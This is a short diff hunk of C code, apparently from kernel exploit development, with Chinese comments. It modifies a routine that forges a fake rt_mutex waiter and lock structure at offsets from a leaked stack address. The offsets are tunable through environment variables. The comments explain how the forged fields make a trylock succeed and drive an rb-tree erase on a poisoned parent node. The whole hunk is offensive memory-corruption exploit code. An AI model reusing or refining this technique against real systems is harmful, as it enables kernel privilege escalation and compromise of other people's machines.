@@ -2465,8 +2465,12 @@ static void stamp_waiter(void)
         uint64_t boff = getenv("G12_BUF_OFF") ? strtoull(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8UL;
         uint64_t bits = (uint64_t)g_stack_base + boff;
         uint64_t waiter = bits + 0x08UL;
-        uint64_t lk = bits + 0x50UL;   /* ★A495: raw_spinlock_t=16B ⇒ wait_lock@0x50..0x60,
-                                        *   于是 rb_root@0x60 / leftmost@0x68 / owner@0x70 与写入偏移自动对齐 */
+        uint64_t lk = bits + (getenv("G12_PS_LK_REL") ? strtoull(getenv("G12_PS_LK_REL"), NULL, 0) : 0x50UL);
+        /* ★A523: lk=bits+0x10 ⇒ mirror 全字段落在第二块(outp, bits+0x10..0x30)：
+         *   wait_lock bits+0x10(fs+0x10=0, 低32=0 ⇒ trylock 必成功, owner字段=0)
+         *   rb_root   bits+0x20(0)  leftmost bits+0x28(0)  owner bits+0x30(0)
+         * ⇒ +0x2fc cbz 走 +0x314 → +0x318 非空节点 → +0x32c erase(毒 parent)
+         * 依据：fs+0x40(第二块) 的写入在 A503 生效，而 fs+0x68(第三块 exp) 三次全无反映 */
         uint64_t target;
         if (getenv("G12_MC_TASKREL"))
             target = (uint64_t)g_task + (uint64_t)strtoull(getenv("G12_MC_TASKREL"), NULL, 0);
